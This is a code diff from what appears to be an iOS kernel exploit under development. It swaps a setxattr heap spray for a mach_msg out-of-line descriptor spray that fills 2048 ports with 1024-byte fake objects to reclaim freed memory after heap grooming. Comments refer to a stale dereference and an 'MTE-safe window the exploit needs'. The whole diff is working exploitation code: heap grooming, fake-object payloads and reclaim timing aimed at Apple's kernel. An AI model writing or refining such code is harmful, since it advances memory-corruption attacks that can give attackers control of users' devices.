@@ -235,37 +235,54 @@ static int spraySurfaces(int n, int vary) {
   return made;
 }
 
-static void spray_fake_objects_0(int count, uint64_t addr_offset_0, uint64_t addr_offset_8) {
-    // 32-byte payload to match the IOSurface object size (kalloc.32)
-    uint8_t payload[32];
-    *(uint64_t*)(payload + 0) = addr_offset_0;
-    *(uint64_t*)(payload + 8) = addr_offset_8;
-    *(uint64_t*)(payload + 16) = 0x4141414141414141;
-    *(uint64_t*)(payload + 24) = 0x4242424242424242;
+#define SPRAY_COUNT 2048
+static mach_port_t gPorts[SPRAY_COUNT];
 
-    // Use the app's Library directory instead of tmp, which is more permissive
-    NSString *libPath = [NSSearchPathForDirectoriesInDomains(NSLibraryDirectory, NSUserDomainMask, YES) firstObject];
-    NSString *tmpPath = [libPath stringByAppendingPathComponent:@"spray_file"];
-    const char *path = [tmpPath UTF8String];
-    
-    int fd = open(path, O_CREAT | O_RDWR, 0644);
-    if (fd < 0) { L(@"open failed: %d", errno); return; }
-    close(fd);
-
-    char name[64];
-    int success_count = 0;
-    for (int i = 0; i < count; i++) {
-        // On iOS, the 'user.' namespace is often blocked. 'com.apple.' is safer.
-        snprintf(name, sizeof(name), "com.apple.spray%d", i); 
-        int ret = setxattr(path, name, payload, 32, 0, 0);
-        if (ret == 0) {
-            success_count++;
-        } else if (i == 0) {
-            // If it fails on the first try, log the exact error so we can see it!
-            L(@"setxattr failed! errno: %d", errno); 
-        }
+static void setup_spray_ports(void) {
+    for (int i = 0; i < SPRAY_COUNT; i++) {
+        mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &gPorts[i]);
+        mach_port_insert_right(mach_task_self(), gPorts[i], gPorts[i], MACH_MSG_TYPE_MAKE_SEND);
     }
-    L(@"spray_fake_objects: actually sprayed %d objects", success_count);
+}
+
+static void spray_fake_objects(uint64_t addr_offset_0, uint64_t addr_offset_8) {
+    // 1024-byte payload to match kalloc.1024
+    uint64_t payload[128]; 
+    
+    // Fill the payload with our markers
+    payload[0] = addr_offset_0;
+    payload[1] = addr_offset_8;
+    for (int i = 2; i < 128; i++) {
+        payload[i] = 0x4141414141414141; // Fill the rest with our marker
+    }
+    
+    struct {
+        mach_msg_header_t header;
+        mach_msg_body_t body;
+        mach_msg_ool_descriptor_t desc;
+    } msg;
+    
+    msg.header.msgh_bits = MACH_MSGH_BITS(MACH_MSG_TYPE_MAKE_SEND, 0) | MACH_MSGH_BITS_COMPLEX;
+    msg.header.msgh_size = sizeof(msg);
+    msg.header.msgh_local_port = MACH_PORT_NULL;
+    msg.body.msgh_descriptor_count = 1;
+    msg.desc.address = payload;
+    msg.desc.size = sizeof(payload); // 1024 bytes
+    msg.desc.deallocate = FALSE;
+    msg.desc.copy = MACH_MSG_VIRTUAL_COPY;
+    msg.desc.type = MACH_MSG_OOL_DESCRIPTOR;
+
+    // Fast spray using pre-allocated ports
+    for (int i = 0; i < SPRAY_COUNT; i++) {
+        msg.header.msgh_remote_port = gPorts[i];
+        mach_msg(&msg.header, MACH_SEND_MSG, msg.header.msgh_size, 0, MACH_PORT_NULL, 0, 0);
+    }
+}
+
+static void cleanup_spray_ports(void) {
+    for (int i = 0; i < SPRAY_COUNT; i++) {
+        mach_port_deallocate(mach_task_self(), gPorts[i]);
+    }
 }
 
 static void spray_fake_objects_2(int count, uint64_t addr_offset_0, uint64_t addr_offset_8) {
@@ -328,7 +345,7 @@ static void spray_fake_objects_3(int count, uint64_t addr_offset_0, uint64_t add
     }
 }
 
-static void spray_fake_objects(int count, uint64_t addr_offset_0, uint64_t addr_offset_8) {
+static void spray_fake_objects_4(int count, uint64_t addr_offset_0, uint64_t addr_offset_8) {
     // 32 bytes (4 uint64_t) to match the exact object size (x20 = 0x20 from earlier logs)
     uint64_t payload[4] = { 
         addr_offset_0, 
@@ -383,6 +400,7 @@ static void freeSpray(void) {
 // the stale deref runs relative to slot reuse; the pre-reuse window is the MTE-safe
 // window the exploit needs.
 static int runReclaim(int iter, int nth) {
+  setup_spray_ports(); // <--- PRE-ALLOCATE PORTS FOR INSTANT SPRAY
   int groom = spraySurfaces(256, 0);
   if (groom < 0) return groom;
   drainSpray(2);                 // keep every 2nd -> ~128 holes
@@ -409,7 +427,8 @@ static int runReclaim(int iter, int nth) {
   // int spray = spraySurfaces(256, iter % 2); // reclaim: frees the 128 groom survivors first, then refills; vary=1 mixes sizes
   // Call our new mach_msg spray instead of IOSurface spray
   freeSpray();
-  spray_fake_objects(2048, 0x4141414141414141, 0x4242424242424242);
+  // Fire the 1024-byte spray instantly
+  spray_fake_objects(0x4141414141414141, 0x4242424242424242);
   int spray = 1; // Just to satisfy the return check
   CKPT(@"reclaim-sprayed");
   gRun = 0;
